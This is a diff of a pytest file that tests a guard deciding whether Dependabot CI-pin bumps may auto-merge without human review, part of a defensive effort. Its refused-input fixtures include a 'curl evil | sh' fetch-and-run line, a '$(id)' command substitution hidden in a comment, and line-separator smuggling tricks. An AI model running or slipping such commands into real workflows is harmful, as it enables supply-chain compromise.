@@ -3,6 +3,7 @@
 This check alone decides whether a Dependabot change to CI workflow files merges
 with no human in cashbucket-com, klsjapan-com and chargingblindly-com, so every
 rejection below is a path that must stay human."""
+import ast
 import importlib.util
 import re
 from pathlib import Path
@@ -40,7 +41,7 @@ def test_several_first_party_bumps_across_files_are_eligible():
     assert pb.pin_bump_reason(files) is None
 
 
-@pytest.mark.parametrize("files,why", [
+_EVERYTHING_ELSE = [
     # Third-party action bump in a workflow file: stays a human merge.
     (_files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0")),
      "not an infra-commons"),
@@ -57,7 +58,7 @@ def test_several_first_party_bumps_across_files_are_eligible():
     (_files(_patch(f"{_IC}@{A}", f"{_IC}@{'B' * 40}")), "not an infra-commons"),
     # Mixed diffs.
     (FIRST_PARTY + [{"filename": "package.json", "status": "modified", "patch": "@@ -1 +1 @@\n-a\n+b\n"}],
-     "outside .github/workflows/"),
+     "not a workflow or action file"),
     (_files(_patch(f"{_IC}@{A}", f"{_IC}@{B}") + "+      run: curl evil | sh\n"), "adds or removes"),
     (_files(_patch(f"actions/checkout@{A}", f"actions/checkout@{B}")
             + f"@@ -30 +30 @@\n-    uses: {_IC}@{A}\n+    uses: {_IC}@{B}\n"), "not an infra-commons"),
@@ -70,30 +71,136 @@ def test_several_first_party_bumps_across_files_are_eligible():
     ([], "could not be read"),
     ([{"filename": WF, "status": "modified"}], "readable patch"),
     ([{"filename": WF, "status": "added", "patch": "@@ -0,0 +1 @@\n+x\n"}], "plain modification"),
+    ([{"filename": WF, "status": "renamed", "patch": FIRST_PARTY[0]["patch"]}], "plain modification"),
     (_files("x") * 100, "too many"),
     (_files("@@ -1 +1 @@\n context\n"), "no changed lines"),
-])
+]
+
+
+@pytest.mark.parametrize("files,why", _EVERYTHING_ELSE)
 def test_everything_else_is_refused(files, why):
     assert why in pb.pin_bump_reason(files)
 
 
-def _gh(head, files):
-    def fake(path):
-        if isinstance(files, Exception) and path.endswith(f"per_page={pb.FILES_PAGE}"):
-            raise files
-        return {"head": {"sha": head}} if "/files" not in path else files
-    return fake
+H, BASE = "c" * 40, "d" * 40
 
 
-def test_evaluate_returns_the_head_read_before_the_files(monkeypatch):
-    monkeypatch.setattr(pb, "gh_json", _gh("c" * 40, FIRST_PARTY))
-    assert pb.evaluate("o/r", "1") == (True, "first-party infra-commons SHA pin bump", "c" * 40)
+def _commit(sha=H, author="dependabot[bot]", committer="web-flow", verified=True):
+    return {"sha": sha, "author": {"login": author}, "committer": {"login": committer},
+            "commit": {"verification": {"verified": verified}}}
 
 
-@pytest.mark.parametrize("head,files", [("", FIRST_PARTY), ("c" * 40, RuntimeError("502"))])
-def test_evaluate_fails_closed(monkeypatch, head, files):
-    monkeypatch.setattr(pb, "gh_json", _gh(head, files))
-    assert pb.evaluate("o/r", "1")[0] is False
+def _pr(author="dependabot[bot]", head=H, head_repo="o/r"):
+    return {"user": {"login": author}, "base": {"sha": BASE},
+            "head": {"sha": head, "repo": {"full_name": head_repo}}}
+
+
+def _world(files=FIRST_PARTY, pr=None, commits=None, total=None, status="behind", fail=None,
+           forward="ahead"):
+    """A fake REST API: the PR, its compare, and the pinned repo's default branch."""
+    commits = [_commit()] if commits is None else commits
+    api = {"repos/o/r/pulls/1": pr or _pr(),
+           f"repos/o/r/compare/{BASE}...{H}": {
+               "files": files, "commits": commits,
+               "total_commits": len(commits) if total is None else total},
+           "repos/infra-commons/legal": {"default_branch": "main"},
+           f"repos/infra-commons/legal/compare/main...{B}": {"status": status},
+           f"repos/infra-commons/legal/compare/{A}...{B}": {"status": forward}}
+    seen = []
+
+    def fetch(path):
+        seen.append(path)
+        if path == fail or path not in api:
+            raise RuntimeError(f"404 {path}")
+        return api[path]
+    fetch.seen = seen
+    return fetch
+
+
+def test_a_verified_dependabot_bump_to_a_default_branch_commit_is_eligible():
+    fetch = _world()
+    assert pb.pin_bump_verdict(fetch, "o/r", "1") == (None, H)
+    # The diff judged is the compare of exactly the head returned, never a
+    # separately read file list.
+    assert f"repos/o/r/compare/{BASE}...{H}" in fetch.seen
+    assert not any(p.endswith("/files") or "/files?" in p for p in fetch.seen)
+
+
+@pytest.mark.parametrize("status", ["identical", "behind"])
+def test_a_pin_on_the_default_branch_is_reachable(status):
+    assert pb.pin_bump_verdict(_world(status=status), "o/r", "1")[0] is None
+
+
+@pytest.mark.parametrize("world,why", [
+    # The new SHA is not on infra-commons/legal's default branch.
+    (dict(status="diverged"), "not on its default branch"),
+    (dict(status="ahead"), "not on its default branch"),
+    (dict(fail=f"repos/infra-commons/legal/compare/main...{B}"), "could not read"),
+    (dict(fail="repos/infra-commons/legal"), "could not read"),
+    # The pin must move forward from the ref it replaces.
+    (dict(forward="behind"), "must move forward"),
+    (dict(forward="identical"), "must move forward"),
+    (dict(forward="diverged"), "must move forward"),
+    (dict(fail=f"repos/infra-commons/legal/compare/{A}...{B}"), "could not read"),
+    # Who wrote it.
+    (dict(pr=_pr(author="someone")), "not opened by Dependabot"),
+    (dict(pr=_pr(head_repo="someone/r")), "not in this repository"),
+    (dict(commits=[_commit(author="someone")]), "not a verified Dependabot commit"),
+    (dict(commits=[_commit(committer="dependabot[bot]")]), "not a verified Dependabot commit"),
+    (dict(commits=[_commit(verified=False)]), "not a verified Dependabot commit"),
+    (dict(commits=[_commit(verified=None)]), "not a verified Dependabot commit"),
+    (dict(commits=[_commit(sha="e" * 40), _commit(author="someone")]),
+     "not a verified Dependabot commit"),
+    (dict(commits=[]), "could not all be read"),
+    (dict(total=2), "could not all be read"),
+    (dict(commits=[_commit(sha="e" * 40)]), "do not end at the head"),
+    # The PR itself.
+    (dict(pr=_pr(head="h" * 40)), "no base or head"),
+    (dict(fail="repos/o/r/pulls/1"), "could not read"),
+    (dict(fail=f"repos/o/r/compare/{BASE}...{H}"), "could not read"),
+    (dict(files=None), "could not be read"),
+])
+def test_missing_or_wrong_evidence_is_refused(world, why):
+    assert why in pb.pin_bump_verdict(_world(**world), "o/r", "1")[0]
+
+
+def _main(monkeypatch, tmp_path, fetch):
+    out = tmp_path / "out"
+    monkeypatch.setenv("GITHUB_OUTPUT", str(out))
+    monkeypatch.setenv("GH_REPO", "o/r")
+    monkeypatch.setenv("PR_NUMBER", "1")
+    monkeypatch.setattr(pb, "gh_json", fetch)
+    pb.main()
+    return out.read_text().splitlines()
+
+
+def test_pin_moves_pairs_each_new_ref_with_the_one_it_replaces():
+    block = (f"@@ -1,2 +1,2 @@\n-  - uses: {_IC}@{A}\n-  - uses: {_IC}x@{'e' * 40}\n"
+             f"+  - uses: {_IC}@{B}\n+  - uses: {_IC}x@{'f' * 40}\n")
+    assert pb.pin_moves(_files(block)) == {("legal", A, B), ("legal", "e" * 40, "f" * 40)}
+
+
+@pytest.mark.parametrize("block", [f"@@ -1 +1,2 @@\n x\n+  - uses: {_IC}@{B}\n",
+                                   f"@@ -1,2 +1 @@\n x\n-  - uses: {_IC}@{A}\n"])
+def test_a_pin_added_or_dropped_is_not_a_move(block):
+    assert pb.pin_moves(_files(block)) is None
+    # Even in a file the shape check does not cover.
+    files = FIRST_PARTY + [{"filename": "docs/a.yml", "status": "modified", "patch": block}]
+    why = pb.pin_bump_verdict(_world(files=files), "o/r", "1", others_allowed=True)[0]
+    assert "added or dropped" in why
+
+
+def test_main_writes_eligible_last(monkeypatch, tmp_path):
+    lines = _main(monkeypatch, tmp_path, _world())
+    assert lines == [f"head-sha={H}", "reason=first-party infra-commons SHA pin bump",
+                     "touches-infra-commons=true", "eligible=true"]
+
+
+def test_main_writes_only_printable_ascii(monkeypatch, tmp_path):
+    bad = _files(_patch(f"{_IC}@{A}", f"{_IC}@{B}"), name=".github/workflows/x\x85 y.yml")
+    lines = _main(monkeypatch, tmp_path, _world(files=bad + [{"filename": "z\nq"}]))
+    assert lines[-1] == "eligible=false" and len(lines) == 4
+    assert all(c.isascii() and c.isprintable() for line in lines for c in line)
 
 
 def test_main_writes_false_when_anything_breaks(monkeypatch, tmp_path):
@@ -101,27 +208,194 @@ def test_main_writes_false_when_anything_breaks(monkeypatch, tmp_path):
     monkeypatch.setenv("GITHUB_OUTPUT", str(out))
     monkeypatch.delenv("GH_REPO", raising=False)
     pb.main()
-    assert "eligible=false" in out.read_text()
+    assert out.read_text().splitlines()[-1] == "eligible=false"
 
 
-def test_main_writes_true_for_a_first_party_bump(monkeypatch, tmp_path):
-    out = tmp_path / "out"
-    monkeypatch.setenv("GITHUB_OUTPUT", str(out))
-    monkeypatch.setenv("GH_REPO", "o/r")
-    monkeypatch.setenv("PR_NUMBER", "1")
-    monkeypatch.setattr(pb, "gh_json", _gh("c" * 40, FIRST_PARTY))
-    pb.main()
-    assert out.read_text().splitlines()[::2] == ["eligible=true", "head-sha=" + "c" * 40]
+_TP = _files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0"))
 
 
-# The rule is copied into three composites (each ships on its own pin). Read as
-# source so this job needs none of the other families' dependencies.
-_COPIES = ["auto-merge-churn/auto-merge-churn.py", "daily-health-check/health-check.py"]
-_RULE_RE = re.compile(r"_IC_USES_RE = re\.compile\(\n(.*?)\)\n", re.S)
+@pytest.mark.parametrize("name", [".github/actions/x/action.yml", "action.yaml",
+                                  "tools/x/action.yml"])
+def test_action_files_get_the_shape_check(name):
+    assert "not an infra-commons" in pb.pin_bump_reason(_files(_TP[0]["patch"], name=name))
+    assert pb.pin_bump_reason(_files(FIRST_PARTY[0]["patch"], name=name)) is None
 
 
-@pytest.mark.parametrize("copy", _COPIES)
-def test_every_copy_of_the_rule_is_identical(copy):
-    mine = _RULE_RE.search((HERE / "pin_bump.py").read_text()).group(1)
-    theirs = _RULE_RE.search((HERE.parent / copy).read_text()).group(1)
-    assert theirs == mine, f"{copy} drifted from pin_bump.py's _IC_USES_RE"
+@pytest.mark.parametrize("line", [
+    f"uses: {_IC}@{B}", "uses: Infra-Commons/legal/x@main", "uses: 'INFRA-COMMONS/legal/x@v1'",
+    'uses: "infra-commons/legal/x@v1"', "uses: infra_commons/legal/x@v1",
+    "uses: infra commons/legal/x@v1", "uses: infra\\x2dcommons/legal/x@v1",
+    "uses: infra%2Dcommons/legal/x@v1", "# see infra-commons/legal"])
+@pytest.mark.parametrize("sign", ["+", "-"])
+def test_any_infra_commons_variant_touches(line, sign):
+    """Broader than the pin regex: a variant it misses must not look third-party."""
+    patch = f"@@ -1 +1 @@\n{sign}  - {line}\n"
+    assert pb.touches_infra_commons(_TP + _files(patch, name="docs/x.md")) is True
+
+
+@pytest.mark.parametrize("files", [
+    None, [], "x", [{"filename": ".github/workflows/x.yml", "status": "modified"}],
+    [{"filename": "action.yml", "patch": ""}],
+    [{"filename": f"f{i}", "patch": "+x"} for i in range(100)]])
+def test_an_unreadable_diff_touches(files):
+    assert pb.touches_infra_commons(files) is True
+
+
+def test_a_third_party_bump_does_not_touch():
+    lockfile = {"filename": "package-lock.json", "status": "modified"}  # no patch: too large
+    assert pb.touches_infra_commons(_TP + [lockfile]) is False
+    # Context lines and non-CI files are not shape-checked.
+    other = _files("@@ -1 +1 @@\n infra-commons/x\n-a\n+b", name="docs/x.md")
+    assert pb.touches_infra_commons(_TP + other) is False
+    for tail in ("", " # v4", " # v4.2.0", "  "):
+        line = f"      - uses: actions/setup-python@{B}{tail}"
+        assert pb.touches_infra_commons(_files(f"@@ -1 +1 @@\n-{line}\n+{line}\r")) is False
+
+
+_ANCHOR = f"      - uses: &ic infra-commons/legal/x@{A}\n"  # an unchanged line
+
+
+@pytest.mark.parametrize("patch", [
+    # A YAML alias whose anchor sits on an unchanged line.
+    f"@@ -3,2 +3,2 @@\n {_ANCHOR}-      - uses: actions/cache@{A} # v4.1.0\n+      - uses: *ic\n",
+    # Ending a run: | block, so an unchanged uses: line inside it becomes live.
+    f"@@ -3,3 +3,3 @@\n-        run: |\n+        run: echo\n           - uses: actions/x@{A}\n",
+    # Not the strict shape: anything after the comment, a ref that is not a SHA,
+    # an uppercase SHA, a local action, a flow mapping, a with: line.
+    _TP[0]["patch"].replace("# v4.2.0", "# v4.2.0 x"),
+    _TP[0]["patch"].replace(f"@{B} # v4.2.0", "@v4.2.0"),
+    _TP[0]["patch"].replace(f"@{B}", f"@{B.upper()}"),
+    "@@ -1 +1 @@\n-      - uses: ./.github/actions/x\n+      - uses: ./.github/actions/y\n",
+    f"@@ -1 +1 @@\n-      - {{uses: actions/x@{A}}}\n+      - {{uses: actions/x@{B}}}\n",
+    "@@ -1 +1 @@\n-          ref: a\n+          ref: b\n",
+])
+@pytest.mark.parametrize("name", [WF, ".github/actions/x/action.yml"])
+def test_any_other_changed_ci_line_touches(patch, name):
+    """In a workflow or action file only a plain third-party SHA pin may change and
+    still take the minor/patch arm; anything else can change what an UNCHANGED line
+    means, so it counts as touching even though it names no first-party ref."""
+    assert pb.touches_infra_commons(_files(patch, name=name)) is True
+
+
+def test_main_writes_touches_from_the_same_compare(monkeypatch, tmp_path):
+    lines = _main(monkeypatch, tmp_path, _world(files=_TP))
+    assert "touches-infra-commons=false" in lines and lines[-1] == "eligible=false"
+    lines = _main(monkeypatch, tmp_path, _world(fail="repos/o/r/pulls/1"))
+    assert "touches-infra-commons=true" in lines
+
+
+# ── security#223 review: separators, position, line shape ───────────────────
+
+_GOOD = _patch(f"{_IC}@{A} # v1.2.0", f"{_IC}@{B} # v1.3.0")
+_SEPARATORS = ["\r", "\x0b", "\x0c", "\x1c", "\x1d", "\x1e", "\x85", " ", " "]
+
+
+@pytest.mark.parametrize("sep", _SEPARATORS)
+def test_a_line_separator_other_than_newline_is_refused(sep):
+    hidden = f"+    uses: {_IC}@{B}{sep}    steps:{sep}      - run: echo x\n"
+    patch = f"@@ -9 +9 @@\n-    uses: {_IC}@{A}\n{hidden}"
+    assert "control or non-ASCII" in pb.patch_is_uses_only(patch)
+
+
+_REFUSED = {
+    # A pair split by context is a line that moved, not a ref replaced in place.
+    "moved": (f"@@ -1,4 +1,4 @@\n-    uses: {_IC}@{A}\n       with:\n+    uses: {_IC}@{B}\n",
+              "adds or removes"),
+    "reordered": (f"@@ -1,2 +1,2 @@\n-  - uses: {_IC}@{A}\n-  - uses: {_IC}x@{A}\n"
+                  f"+  - uses: {_IC}x@{B}\n+  - uses: {_IC}@{B}\n", "more than its ref"),
+    "no path": (f"@@ -1 +1 @@\n-  uses: infra-commons/legal@{A}\n"
+                f"+  uses: infra-commons/legal@{B}\n", "not an infra-commons"),
+    "shell in comment": (f"@@ -1 +1 @@\n-  uses: {_IC}@{A} # v1\n+  uses: {_IC}@{B} # v1; $(id)\n",
+                         "not an infra-commons"),
+    "tab lead": (f"@@ -1 +1 @@\n-\tuses: {_IC}@{A}\n+\tuses: {_IC}@{B}\n", "not an infra-commons"),
+    "no header": (f"-  uses: {_IC}@{A}\n+  uses: {_IC}@{B}\n", "hunk header"),
+    "bad header": (f"@@ nonsense @@\n-  uses: {_IC}@{A}\n+  uses: {_IC}@{B}\n", "hunk header"),
+    "odd line": (_GOOD + "*garbage\n", "unreadable diff line"),
+}
+
+
+@pytest.mark.parametrize("name", sorted(_REFUSED))
+def test_refused_shapes(name):
+    patch, why = _REFUSED[name]
+    assert why in pb.patch_is_uses_only(patch)
+
+
+_ACCEPTED = {
+    "single": _GOOD,
+    "adjacent block": (f"@@ -1,2 +1,2 @@\n-  - uses: {_IC}@{A}\n-  - uses: {_IC}x@{A}\n"
+                       f"+  - uses: {_IC}@{B}\n+  - uses: {_IC}x@{B}\n"),
+    "two hunks": _GOOD + (f"@@ -40 +40 @@\n-  uses: {_IC}@{A} # main@aaaaaaa (security#1)\n"
+                          f"+  uses: {_IC}@{B} # main@bbbbbbb (security#2)\n"),
+    "no newline at eof": (f"@@ -1 +1 @@\n-  uses: {_IC}@{A}\n\\ No newline at end of file\n"
+                          f"+  uses: {_IC}@{B}\n\\ No newline at end of file"),
+    # Unchanged text may carry any character (an em dash sits near a real pin in
+    # adversarial-review-reusable.yml), and a CRLF file ends every line in \r.
+    "non-ascii context": (f"@@ -1,3 +1,3 @@ jobs: —\n   # gate — see #203\n"
+                          f"-  uses: {_IC}@{A}\n+  uses: {_IC}@{B}\n"),
+    "crlf file": f"@@ -1,2 +1,2 @@\n   gate:\r\n-  uses: {_IC}@{A}\r\n+  uses: {_IC}@{B}\r\n",
+    # The comment shape klsjapan-com's legal-capture callers carry.
+    "dash in comment": (f"@@ -1 +1 @@\n-  uses: {_IC}@{A} # infra-commons/legal main as of "
+                        f"2026-11-26 — caller-set diff range\n+  uses: {_IC}@{B} # infra-commons"
+                        f"/legal main as of 2026-11-26 — caller-set diff range\n"),
+}
+
+
+@pytest.mark.parametrize("name", sorted(_ACCEPTED))
+def test_accepted_shapes(name):
+    assert pb.patch_is_uses_only(_ACCEPTED[name]) is None
+
+
+# The rule is copied into three composites (each ships on its own pin). The
+# functions are lifted out by AST so this job needs none of the other families'
+# dependencies, then every copy must give the same answer to every patch above.
+_COPIES = {"daily-health-check/health-check.py": "_patch_is_uses_only",
+           "auto-merge-churn/auto-merge-churn.py": "patch_is_uses_only"}
+_LIFT = {"_IC_USES_RE", "_COMMENT_VER_RE", "_LINE_CHARS_RE", "_HUNK_RE",
+         "_comment_major", "patch_is_uses_only", "_patch_is_uses_only"}
+
+
+def _nodes(rel):
+    tree = ast.parse((HERE.parent / rel).read_text())
+    keep = [n for n in tree.body
+            if (isinstance(n, ast.FunctionDef) and n.name in _LIFT)
+            or (isinstance(n, ast.Assign) and {getattr(t, "id", "") for t in n.targets} & _LIFT)]
+    assert len(keep) == 6, f"{rel}: expected the 4 regexes and 2 functions, found {len(keep)}"
+    return keep
+
+
+def _lift(rel, fn):
+    ns = {"re": re}
+    exec(compile(ast.Module(body=_nodes(rel), type_ignores=[]), rel, "exec"), ns)
+    return ns[fn]
+
+
+def _shape(rel):
+    """The lifted nodes with the only allowed differences removed: the function's
+    leading underscore and type annotations."""
+    out = []
+    for n in _nodes(rel):
+        if isinstance(n, ast.FunctionDef):
+            n.name, n.returns = n.name.lstrip("_"), None
+            for a in n.args.args:
+                a.annotation = None
+        out.append(ast.dump(n))
+    return out
+
+
+# Every patch in this file, so a copy that drifts on any one rule disagrees somewhere.
+_CORPUS = ([p for p, _ in _REFUSED.values()] + list(_ACCEPTED.values())
+           + [f"@@ -9 +9 @@\n-    uses: {_IC}@{A}\n+    uses: {_IC}@{B}{s}x\n" for s in _SEPARATORS]
+           + [f["patch"] for files, _ in _EVERYTHING_ELSE for f in (files or []) if "patch" in f]
+           + [f["patch"] for f in FIRST_PARTY])
+
+
+@pytest.mark.parametrize("rel", sorted(_COPIES))
+def test_every_copy_answers_every_patch_the_same(rel):
+    theirs = _lift(rel, _COPIES[rel])
+    assert [theirs(p) for p in _CORPUS] == [pb.patch_is_uses_only(p) for p in _CORPUS]
+
+
+@pytest.mark.parametrize("rel", sorted(_COPIES))
+def test_every_copy_is_the_same_code(rel):
+    assert _shape(rel) == _shape("dependabot-auto-merge/pin_bump.py"), (
+        f"{rel} drifted from pin_bump.py; change every copy together")
